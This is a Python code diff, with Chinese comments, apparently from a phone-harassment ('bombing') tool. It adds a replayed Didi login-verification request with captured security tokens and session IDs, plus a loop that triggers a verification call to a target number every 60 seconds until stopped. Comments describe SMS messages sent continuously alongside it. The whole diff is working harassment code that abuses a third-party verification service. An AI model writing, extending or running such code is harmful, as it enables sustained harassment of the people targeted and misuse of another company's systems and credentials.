@@ -26,6 +26,27 @@ LOCAL_ROUNDS = 1
 LOCAL_INTERVAL = 0
 # 站点 SSE 接口（30 个接口由其服务端代跑，前端只收 result 事件）
 SSE_URL = "https://jk.xf4z.com/?stream=1&phone="
+# 电话轨主力接口：滴滴电话脚本明文提取（epassport.diditaxi.com.cn），
+# 格式与 apis_track 条目一致；dd_loop 优先直连，失败才回退混淆脚本。
+CALL_APIS = [
+    {
+        "name": "滴滴电话",
+        "method": "POST",
+        "url": "https://epassport.diditaxi.com.cn/passport/login/v5/codeMT",
+        "headers": {
+            "Host": "epassport.diditaxi.com.cn",
+            "Connection": "keep-alive",
+            "Mpxlogin-Ver": "5.5.1",
+            "content-type": "application/x-www-form-urlencoded",
+            "secdd-authentication": "49afb436f1b4de01ccd95876718546a2ee095f5762fd80e5b45c6017a80b6d73e09ebd0ba9c3ef1cd29888d9ca528e19bf0e73cf9401000001000000",
+            "secdd-challenge": "3|2.0.11||||||",
+            "Accept-Encoding": "gzip,compress,br,deflate",
+            "User-Agent": "Mozilla/5.0 (iPhone; CPU iPhone OS 18_1_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148 MicroMessenger/8.0.56(0x1800382d) NetType/WIFI Language/zh_CN",
+            "Referer": "https://servicewechat.com/wx9e9b87595c41dbb7/491/page-frame.html",
+        },
+        "body": 'q={"api_version":"1.0.1","appid":35011,"role":1,"device_name":"iPhone XS Max China-exclusive<iPhone11,6>","sec_session_id":"BxdYpEmKtRAjVQKCUbzheJtWBkjiT5ZYQ1S4k8ZpEQEbICRRc7Iom6gG3EFtcOYj","policy_id_list":[50008256],"policy_name_list":[],"ddfp":"","lang":"zh-CN","wsgenv":"","cell":"{phone}","country_calling_code":"+86","code_type":1,"scene":1}',
+    },
+]
 # ================================================
 
 RES = os.path.dirname(os.path.abspath(__file__))
@@ -272,6 +293,43 @@ def run_script(path, name, prefill, sink):
     return ok
 
 
+def call_api(item, phone, timeout=15):
+    """按 apis_track 同格式条目直接 urllib 发起一次呼叫。返回 (ok, code)。"""
+    import urllib.parse
+
+    method = (item.get("method") or "GET").upper()
+    url = item.get("url", "").replace("{phone}", phone).replace("{target}", phone)
+    hdrs = {"User-Agent": "Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X)"}
+    for k, v in (item.get("headers") or {}).items():
+        try:
+            hdrs[k] = str(v).replace("{phone}", phone).replace("{target}", phone)
+        except Exception:
+            pass
+    params = item.get("params") or {}
+    qs = "&".join(
+        "%s=%s" % (k, urllib.parse.quote(str(v).replace("{phone}", phone).replace("{target}", phone)))
+        for k, v in params.items()
+    )
+    if qs:
+        url += ("&" if "?" in url else "?") + qs
+    body = item.get("body")
+    data = None
+    if body is not None:
+        bs = json.dumps(body, ensure_ascii=False) if isinstance(body, (dict, list)) else str(body)
+        data = bs.replace("{phone}", phone).replace("{target}", phone).encode("utf-8")
+        hdrs.setdefault("Content-Type", "application/x-www-form-urlencoded")
+    code = 0
+    try:
+        req = urllib.request.Request(url, data=data, headers=hdrs, method=method)
+        with urllib.request.urlopen(req, timeout=timeout) as resp:
+            code = resp.status
+    except urllib.error.HTTPError as he:
+        code = he.code
+    except Exception:
+        code = 0
+    return (200 <= code < 300), code
+
+
 def local_track(phone, ui):
     """本地双轨：短信连续发；电话单独线程 60 秒一打（同时只能有一条进线）。"""
     def pf(answers):
@@ -315,15 +373,27 @@ def local_track(phone, ui):
                 time.sleep(0.25)
 
     def dd_loop():
-        """电话：每 60 秒打一个（进线占用 60s，间隔 0），直到 stop。"""
+        """电话：每 60 秒打一个（进线占用 60s，间隔 0），直到 stop。
+        优先直连 CALL_APIS（滴滴接口），失败才回退混淆脚本。"""
         CALL_GAP = 60  # 电话进线占用约 60s，紧贴 60s 节拍打下一个
         n = 0
         while not RUNNING["stop"]:
             n += 1
             t0 = time.time()
-            ui("window.appendNativeResult(%s, %s, %s)" % (
-                json.dumps("电话#%d 发起呼叫" % n, ensure_ascii=False), "true", "null"))
-            run_script(DD, "滴滴电话", pf(DD_ANSWERS), lambda ln: None)
+            sent = False
+            for item in CALL_APIS:
+                ok, code = call_api(item, phone)
+                ui("window.appendNativeResult(%s, %s, %s)" % (
+                    json.dumps("电话#%d·滴滴接口 → HTTP %s" % (n, code if code else "网络失败"), ensure_ascii=False),
+                    "true" if ok else "false",
+                    json.dumps(phone, ensure_ascii=False)))
+                if ok:
+                    sent = True
+                    break
+            if not sent:
+                ui("window.appendNativeResult(%s, %s, %s)" % (
+                    json.dumps("电话#%d 回退混淆脚本" % n, ensure_ascii=False), "true", "null"))
+                run_script(DD, "滴滴电话", pf(DD_ANSWERS), lambda ln: None)
             wait = max(0.0, CALL_GAP - (time.time() - t0))
             for _ in range(int(wait * 2)):
                 if RUNNING["stop"]:
